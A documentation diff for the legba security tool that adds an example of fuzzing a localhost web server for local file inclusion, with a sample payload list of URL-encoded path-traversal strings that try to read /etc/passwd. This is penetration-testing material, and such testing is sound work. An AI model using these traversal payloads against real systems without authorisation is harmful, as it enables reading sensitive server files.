@@ -87,6 +87,26 @@ legba http.enum \
     --target http://localhost:8888/wp-content/plugins/{PAYLOAD}/readme.txt \
     --http-success-codes 200 
 ```
+
+LFI vulnerability fuzzing:
+
+```sh
+legba http.enum \
+    --payloads data/lfi.txt \
+    --target http://localhost:8888/ \
+    --http-success-string "root:"
+```
+
+The `data/lfi.txt` would be something like:
+
+```
+?page=..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
+file?filename=..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5cetc/passwd
+...
+... and so on ...
+...
+```
+
 ### Misc HTTP Requests
 
 HTTP Post Request (Wordpress wp-login.php page):
